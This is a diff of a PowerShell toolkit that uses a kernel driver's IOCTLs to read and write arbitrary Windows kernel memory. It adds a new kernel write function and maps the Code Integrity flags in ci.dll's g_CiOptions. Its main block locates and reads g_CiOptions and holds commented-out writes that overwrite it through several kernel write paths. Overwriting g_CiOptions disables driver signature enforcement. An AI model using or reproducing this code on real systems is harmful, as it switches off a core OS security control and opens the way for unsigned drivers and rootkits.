@@ -2002,12 +2002,14 @@ function Invoke-VARead {
         [Parameter(Mandatory)][IntPtr]$Handle,
         [Parameter(Mandatory)][Int64]$VA,
         [int]$BlockSize = 8,
-        [switch]$AsLong
+        [switch]$AsLong,
+        [switch]$AsInt,
+        [switch]$AsByte
     )
     Assert-KernelHandle $Handle
     if ($VA -ge 0L) { return $null }
 
-    $readSize = if ($AsLong) { 8 } else { $BlockSize }
+    $readSize = if ($AsLong -or $AsInt -or $AsByte) { [Math]::Max($BlockSize, 8) } else { $BlockSize }
     if ($readSize -le 0) { return $null }
 
     $res = Read-KernelVaToUserAlloc -Handle $Handle -TargetVA $VA -Size $readSize
@@ -2018,6 +2020,12 @@ function Invoke-VARead {
     try {
         if ($AsLong) {
             return [Int64][Marshal]::ReadInt64($res.AllocatedUserPtr, 0)
+        }
+        if ($AsInt) {
+            return [Int32][Marshal]::ReadInt32($res.AllocatedUserPtr, 0)
+        }
+        if ($AsByte) {
+            return [byte][Marshal]::ReadByte($res.AllocatedUserPtr, 0)
         }
         $bytes = New-Object byte[] $readSize
         [Marshal]::Copy($res.AllocatedUserPtr, $bytes, 0, $readSize)
@@ -5728,18 +5736,7 @@ function Write-KernelViaCr0 {
     }
 }
 
-# -----------------------------------------------------------------------
 # Write-KernelViaMdl  IOCTL_MDL_WRITE (0x81F)
-# -----------------------------------------------------------------------
-# Writes arbitrary bytes to a kernel virtual address by building an MDL
-# over the target range and remapping it with write access.
-# No CR0 manipulation, no PTE walk, no IRQL raise needed.
-#
-# Usage:
-#   Write-KernelViaMdl -Handle $h -TargetVA 0xFFFFF80012345000 -Data @(0xCC, 0xCC)
-#   Write-KernelViaMdl -Handle $h -TargetVA $addr -Data ([System.Text.Encoding]::ASCII.GetBytes("AAAA"))
-#
-
 function Write-KernelViaMdl {
     [CmdletBinding()]
     param(
@@ -5782,26 +5779,49 @@ function Write-KernelViaMdl {
     }
 }
 
-# -----------------------------------------------------------------------
-# Invoke-AtomicPatch IOCTL_ATOMIC_PATCH (0x820)
-# -----------------------------------------------------------------------
-# Performs an 8-byte atomic compare-exchange at a kernel virtual address.
-# The driver maps the backing physical page writable via MmMapIoSpace and
-# uses InterlockedCompareExchange64, so it works even on read-only pages.
-#
-# Returns a PSObject with:
-#   .Success        $true if the exchange happened (Previous == Expected)
-#   .PreviousValue  the 8-byte value that was at TargetVA before the call
-#   .NtStatus       raw NTSTATUS from the IOCTL
-#
-# Usage:
-#   # Patch 8 bytes at a kernel address (unconditional read first):
-#   $cur = Invoke-VARead -Handle $h -Address $addr -Size 8
-#   $old = [BitConverter]::ToInt64($cur, 0)
-#   $result = Invoke-AtomicPatch -Handle $h -TargetVA $addr -Expected $old -New 0x9090909090909090
-#   if ($result.Success) { "Patched!" }
-#
+# Write-KernelViaMdlProtect IOCTL_MDL_PROTECT_WRITE (0x821)
+function Write-KernelViaMdlProtect {
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory)]
+        [IntPtr] $Handle,
+        [Parameter(Mandatory)]
+        [Int64] $TargetVA,
+        [Parameter(Mandatory)]
+        [byte[]] $Data
+    )
 
+    if ($Data.Length -eq 0) {
+        Write-Warning "Write-KernelViaMdlProtect: empty data."
+        return $null
+    }
+    if ($Data.Length -gt 65536) {
+        Write-Warning "Write-KernelViaMdlProtect: data exceeds 64 KB limit."
+        return $null
+    }
+
+    # Header: TargetVA(8) + Size(4) + Reserved(4) = 16 bytes  (MDL_WRITE_REQUEST)
+    $headerSize = 16
+    $totalSize  = $headerSize + $Data.Length
+    $ioctl      = [UInt32]((0x22 -shl 16) -bor (0x821 -shl 2))
+
+    $buf = [Marshal]::AllocHGlobal($totalSize)
+    try {
+        [Marshal]::WriteInt64($buf, 0, [Int64]$TargetVA)
+        [Marshal]::WriteInt32($buf, 8, $Data.Length)
+        [Marshal]::WriteInt32($buf, 12, 0)   # Reserved
+
+        [Marshal]::Copy($Data, 0, [IntPtr]($buf.ToInt64() + $headerSize), $Data.Length)
+
+        $ret = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode $ioctl -InOutPtr $buf -InputSize $totalSize -OutputSize 0
+        return $ret
+    }
+    finally {
+        [Marshal]::FreeHGlobal($buf)
+    }
+}
+
+# Invoke-AtomicPatch IOCTL_ATOMIC_PATCH (0x820)
 function Invoke-AtomicPatch {
     [CmdletBinding()]
     param(
@@ -8789,6 +8809,48 @@ function Format-FirmwareTables {
     #>
 }
 #endregion
+#region CI
+
+# g_CiOptions — Code Integrity runtime flags (ci.dll)
+#
+# Verified against ci.dll + ci.pdb
+#   PDB GUID : {79518881-5227-1837-BC75-2406FC8168D6}
+#   g_CiOptions RVA : 0x3A238  (.data section)
+#   Initial value   : 0x19929  (bits 0,3,5,8,11,12,15,16)
+#
+# Sources: CiInitialize (.text), CipUpdateCodeIntegrityOptions (PAGE),
+#          HVCI query path (PAGE @ 0x5D523), WDAC trust path (PAGE @ 0x63C70)
+
+[Flags()]
+enum CodeIntegrityOptions {
+    None                    = 0x0000
+    CiDebugFlag0            = 0x0001      # Registry: DebugFlags bit 0. In default value.
+    Enabled                 = 0x0002      # CI enforcement active. TEST cl,2 on g_CiOptions.
+    CiOption4               = 0x0004      # TEST al,4 on g_CiOptions @ 0x51E03. Purpose undetermined.
+    TestSign                = 0x0008      # BCD TESTSIGNING option. In default value.
+    AllowDebugWithEnabled   = 0x0010      # Registry: DebugFlags bit 4.
+    FlightSign              = 0x0020      # SI policy: allow flight-signed code. In default value.
+    UmciAuditMode           = 0x0040      # Registry: UMCIAuditMode = 1. Written to g_CiOptions @ 0x46741.
+    UmciNoDebugBreak        = 0x0080      # Registry: UMCINoDebugBreak = 1. Written to g_CiOptions @ 0x46750.
+    UmciEnabled             = 0x0100      # SI policy: User-Mode CI enabled. In default value. BTS @ 0x369B.
+    SiPolicyOption2         = 0x0200      # SI policy flags bit 2. BTS ecx,9 in CipUpdate.
+    CiDebugFlag10           = 0x0400      # Registry: DebugFlags bit 10. TEST @ 0x56909.
+    SiPolicyOption4         = 0x0800      # In default value (0x19929). Purpose undetermined.
+    SiPolicyOption6         = 0x1000      # SI policy flags bit 6. In default value. BTS @ 0x3751.
+                                          # bit 13 (0x2000) — not in g_CiOptions; HVCI output struct only
+    HvciIumEnabled          = 0x4000      # VTL1 HVCI option 0x04 Isolated User Mode. BTS @ 0x45690. 6 TEST refs.
+    HvciKmciEnabled         = 0x8000      # VTL1 HVCI option 0x02 Kernel-Mode CI. In default value. BTS @ 0x45542.
+    HvciKmciStrictMode      = 0x10000     # VTL1 HVCI option 0x20 Strict mode. In default value. BTS @ 0x45683.
+    HvciStrictSuffix        = 0x20000     # BT on g_CiOptions @ 0x5D544 → sets HVCI query output bit 31.
+    HvciOption40000         = 0x40000     # BT on g_CiOptions @ 0x5D52C → sets HVCI query output bit 0.
+    HvciOption80000         = 0x80000     # BT on g_CiOptions @ 0x5D538 → sets HVCI query output bit 1.
+                                          # bit 20 (0x100000) — not observed
+    HvciDisableAllowed      = 0x200000    # VTL1 HVCI option 0x40 allows disabling HVCI. BTS @ 0x4569D.
+                                          # bit 22 (0x400000) — not observed
+    TestCertTrustedByPolicy = 0x800000    # WDAC policy trusts test code-signing CA. BTS directly @ 0x63C70.
+    TestSignTrustedByPolicy = 0x1000000   # WDAC policy trusts TestSign EKU. Not confirmed in this build.
+}
+#endregion
 
 Clear-Host
 Write-Host
@@ -8832,6 +8894,17 @@ try {
 
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
+
+    # g_CiOptions Value
+    $CiBase = Get-KernelModuleList | ? Name -EQ 'ci.dll' | select -ExpandProperty ImageBase
+    $CiRVA  = Resolve-SymbolRva -BinaryPath "C:\Windows\System32\ci.dll" -FunctionName g_CiOptions
+    $CiVal  = Invoke-VARead -Handle $hFile -VA ($CiBase + $CiRVA) -BlockSize 4
+    $ciRaw = [System.BitConverter]::ToUInt32($CiVal, 0)
+    $matchedFlags = [System.Enum]::GetValues([CodeIntegrityOptions]) | Where-Object {
+        $val = [uint32]$_
+        $val -ne 0 -and (($ciRaw -band $val) -eq $val)
+    }
+    "g_CiOptions Flags: {0}" -f ($(if ($matchedFlags) { $matchedFlags -join ', ' } else { 'None' }))
 
     Get-KernelModuleList | ? Name -Match KernelHelper.sys
     Get-KernelDriverList -Handle $hFile -DriverName KernelHelper.sys
@@ -8906,18 +8979,19 @@ try {
     # Now Read/write VA. ! 
 
     # P/A Write 
-    # $TargetVA = [Int64]-8787192274376
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
     # $Data     = ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
     # $PA       = Resolve-VaToPa -Handle $hFile -Va $TargetVA
     # Write-PhysicalMemory -Handle $hFile -PhysicalAddress $PA -Bytes $Data
 
     # Write Kernel ViaMdl
-    # $TargetVA = [Int64]-8787192274376
-    # Write-KernelViaMdl -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
-    # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
+    # Write-KernelViaMdl -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]5))
+    # Write-KernelViaMdlProtect -Handle $hFile -TargetVA $TargetVA -Data ([Byte[]][System.BitConverter]::GetBytes([Int32]3))
+    # Invoke-VARead -Handle $hFile -VA $TargetVA -AsInt
 
     # Write Kernel Via Cr0 Mode
-    # $TargetVA = [Int64]-8787192274376
+    # $TargetVA = [Int64]($CiBase + $CiRVA)
     # Write-KernelViaCr0 -Handle $hFile -TargetVA $TargetVA -Bytes ([Byte[]][System.BitConverter]::GetBytes([Int32]2))
     # Invoke-VARead -Handle $hFile -VA $TargetVA -BlockSize 4
 
